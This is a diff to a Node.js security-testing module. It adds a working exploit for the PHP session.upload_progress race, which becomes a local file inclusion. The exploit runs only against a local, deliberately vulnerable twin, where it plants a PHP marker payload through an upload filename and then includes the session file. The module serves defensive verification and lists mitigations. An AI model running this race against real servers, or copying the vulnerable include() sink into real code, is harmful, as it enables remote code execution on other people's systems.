@@ -19,6 +19,17 @@
 
 import http from 'node:http';
 import https from 'node:https';
+import fs from 'node:fs';
+import os from 'node:os';
+import path from 'node:path';
+import net from 'node:net';
+import crypto from 'node:crypto';
+import { spawn, spawnSync } from 'node:child_process';
+import { OUTCOME, result, PROOF_CLASS, withTwin } from './active-proof.mjs';
+
+// This module is ACTIVE-PROOF: it executes the upload-progress race against a
+// digital twin and grades by OBSERVATION (never a hardcoded verdict).
+export const PROOF_CLASS_OF_MODULE = PROOF_CLASS.ACTIVE;
 
 // The interim mitigation the advisory names; every finding LEADS its fix with this.
 export const MITIGATION = 'session.upload_progress.enabled=0';
@@ -112,8 +123,11 @@ function fetchSurface(url) {
   });
 }
 
-// Part-6 finding object (shape matches security-test.mjs findingMarker output).
-function finding(id, severity, label, proof, fix) { return { id, severity, cat: 'exposure', label, proof, fix }; }
+// Reconnaissance object. assessPhpShell only FINGERPRINTS the surface — it runs
+// no extraction — so its outcome is SURFACE (never a finding). The active chain
+// lives in provePhpShell() below, which grades PROVEN/SHIELDED/SURFACE by
+// observation against a twin. `label` is kept for the legacy renderer.
+function finding(id, severity, label, proof, fix) { return { id, severity, cat: 'exposure', outcome: 'SURFACE', label, proof, fix }; }
 const slug = (name) => (name ? name.toLowerCase().replace(/[^a-z0-9]+/g, '-') : 'php');
 
 // Assess one target non-destructively. Returns { findings:[...], note }.
@@ -169,4 +183,109 @@ export function phpShellSelfTest() {
   });
   const pass = out.filter((c) => c.ok).length;
   return { pass, total: out.length, cases: out };
+}
+
+// ---------------------------------------------------------------------------
+// ACTIVE PROOF — execute the upload-progress race against a PHP digital twin.
+// Bounded to marker READBACK (never a shell), loopback-twin-only, graded by
+// OBSERVATION: PROVEN only if the planted marker echoes out of the included
+// session file; SHIELDED only if a mitigated twin's control blocked it; SURFACE
+// if it could not run or did not win (inconclusive). No verdict is hardcoded.
+const FIX = 'Interim mitigation now: set ' + MITIGATION + ' (and session.upload_progress.cleanup=1); then apply the fixed PHP build (CVE-2026-115560) and audit include()/require() for any user-influenced path reaching the session file.';
+const sleep = (ms) => new Promise((r) => setTimeout(r, ms));
+
+function resolvePhp() {
+  const r = spawnSync('sh', ['-c', 'command -v php'], { encoding: 'utf8' });
+  const p = (r.stdout || '').trim();
+  return p && fs.existsSync(p) ? p : null;
+}
+function freePort() { return new Promise((res, rej) => { const s = net.createServer(); s.on('error', rej); s.listen(0, '127.0.0.1', () => { const { port } = s.address(); s.close(() => res(port)); }); }); }
+function httpGet(url) {
+  return new Promise((resolve) => {
+    let u; try { u = new URL(url); } catch { return resolve({ status: null, body: '' }); }
+    const req = http.request({ hostname: u.hostname, port: u.port, path: u.pathname + u.search, method: 'GET', timeout: 3000, headers: { cookie: 'PHPSESSID=' + (u.searchParams.get('sid') || '') } }, (res) => {
+      let b = ''; res.on('data', (d) => { if (b.length < 65536) b += d; }); res.on('end', () => resolve({ status: res.statusCode, body: b }));
+    });
+    req.on('timeout', () => { req.destroy(); resolve({ status: null, body: '' }); });
+    req.on('error', () => resolve({ status: null, body: '' }));
+    req.end();
+  });
+}
+async function waitReachable(url, ms) { const end = Date.now() + ms; while (Date.now() < end) { const r = await httpGet(url); if (r.status) return true; await sleep(60); } return false; }
+
+// Keep a multipart upload in flight so the session file holds the attacker-named
+// progress payload while the LFI sink is polled. The classic session.upload_progress
+// technique reflects the uploaded file's filename into the session file.
+function raceUpload(baseUrl, sid, payload, stop) {
+  return new Promise((resolve) => {
+    const u = new URL(baseUrl + '/vuln.php');
+    const boundary = '----armor' + crypto.randomBytes(8).toString('hex');
+    const head = `--${boundary}\r\nContent-Disposition: form-data; name="PHP_SESSION_UPLOAD_PROGRESS"\r\n\r\narmor\r\n`
+      + `--${boundary}\r\nContent-Disposition: form-data; name="f"; filename="${payload}"\r\nContent-Type: application/octet-stream\r\n\r\n`;
+    const tail = `\r\n--${boundary}--\r\n`;
+    const req = http.request({ hostname: u.hostname, port: u.port, path: u.pathname, method: 'POST',
+      headers: { 'content-type': 'multipart/form-data; boundary=' + boundary, cookie: 'PHPSESSID=' + sid, 'transfer-encoding': 'chunked' } }, (res) => { res.resume(); res.on('end', resolve); });
+    req.on('error', resolve);
+    req.write(head);
+    // Dribble the file body so the upload stays in progress; stop when told.
+    (function pump() { if (stop.v) { try { req.end(tail); } catch { resolve(); } return; } try { req.write('A'.repeat(4096)); } catch { return resolve(); } setTimeout(pump, 30); })();
+  });
+}
+
+async function uploadProgressAttempt(twin) {
+  if (!/^http:\/\/127\.0\.0\.1:\d+$/.test(twin.baseUrl)) return result(OUTCOME.SURFACE, { id: 'php-shell:upload-progress', reason: 'active proof refused: target is not a loopback twin', fix: FIX });
+  const marker = 'ARMOR-PROVE-' + crypto.randomBytes(8).toString('hex');
+  const sid = crypto.randomBytes(13).toString('hex');
+  const payload = '<?php echo "' + marker + '"; ?>';
+  const log = ['planted payload in upload filename; session sid=' + sid, 'mitigated-twin=' + twin.mitigated];
+  const stop = { v: false };
+  const uploader = raceUpload(twin.baseUrl, sid, payload, stop).catch(() => {});
+  let proven = false;
+  for (let i = 0; i < 50 && !proven; i++) {
+    const inc = await httpGet(twin.baseUrl + '/vuln.php?page=' + encodeURIComponent(twin.sess + '/sess_' + sid) + '&sid=' + sid);
+    if (inc.body && inc.body.indexOf(marker) >= 0) proven = true;
+    await sleep(40);
+  }
+  stop.v = true; await uploader;
+  log.push('included session file sess_' + sid + ' via ?page= LFI sink x' + '(polled)');
+  if (proven) return result(OUTCOME.PROVEN, { id: 'php-shell:upload-progress', severity: 'high', receipt: 'marker ' + marker + ' echoed from the included session file sess_' + sid, chainLog: log, fix: FIX });
+  if (twin.mitigated) return result(OUTCOME.SHIELDED, { id: 'php-shell:upload-progress', severity: 'high', control: MITIGATION + ' (+ session.upload_progress.cleanup=1)', receipt: 'race executed; the session file carried no attacker payload and the LFI include returned nothing', chainLog: log, fix: FIX });
+  return result(OUTCOME.SURFACE, { id: 'php-shell:upload-progress', reason: 'race executed against the vulnerable twin but did not win within the window (inconclusive)', chainLog: log, fix: FIX });
+}
+
+function phpTwinSpec({ mitigated }) {
+  return {
+    runtime: 'php',
+    available: () => Boolean(resolvePhp()),
+    start: async () => {
+      const php = resolvePhp();
+      const root = fs.mkdtempSync(path.join(os.tmpdir(), 'armor-php-twin-'));
+      const sess = path.join(root, 'sess'); fs.mkdirSync(sess);
+      fs.writeFileSync(path.join(root, 'vuln.php'), '<?php session_start(); $p=$_GET["page"]??""; if($p!==""){ @include($p); } echo "TWIN-OK"; ?>\n');
+      const ini = ['session.save_path=' + sess, 'session.upload_progress.enabled=' + (mitigated ? '0' : '1'),
+        'session.upload_progress.cleanup=' + (mitigated ? '1' : '0'), 'session.upload_progress.name=PHP_SESSION_UPLOAD_PROGRESS',
+        'session.use_strict_mode=0', 'file_uploads=On', 'upload_max_filesize=8M', 'post_max_size=16M'].join('\n') + '\n';
+      const iniPath = path.join(root, 'twin.ini'); fs.writeFileSync(iniPath, ini);
+      const port = await freePort();
+      const proc = spawn(php, ['-S', '127.0.0.1:' + port, '-c', iniPath, '-t', root], { stdio: 'ignore' });
+      const baseUrl = 'http://127.0.0.1:' + port;
+      await waitReachable(baseUrl + '/vuln.php', 3000);
+      return { baseUrl, sess, mitigated, teardown: async () => { try { proc.kill('SIGKILL'); } catch {} try { fs.rmSync(root, { recursive: true, force: true }); } catch {} } };
+    },
+  };
+}
+
+/**
+ * The active-proof builders for the PROVE->PLUG->RETEST->SHIP loop.
+ *  prove()  runs the race against a VULNERABLE twin (upload_progress on).
+ *  retest() runs the same race against a MITIGATED twin (the plugged state).
+ * On a seat without PHP, both grade SURFACE (honest: not attempted) — never a
+ * fabricated PROVEN. `assessPhpShell` remains the SURFACE-only reconnaissance.
+ */
+export function provePhpShell() {
+  return {
+    proofClass: PROOF_CLASS.ACTIVE,
+    prove: () => withTwin(phpTwinSpec({ mitigated: false }), uploadProgressAttempt, { id: 'php-shell:upload-progress', severity: 'high', fix: FIX }),
+    retest: () => withTwin(phpTwinSpec({ mitigated: true }), uploadProgressAttempt, { id: 'php-shell:upload-progress', severity: 'high', fix: FIX }),
+  };
 }
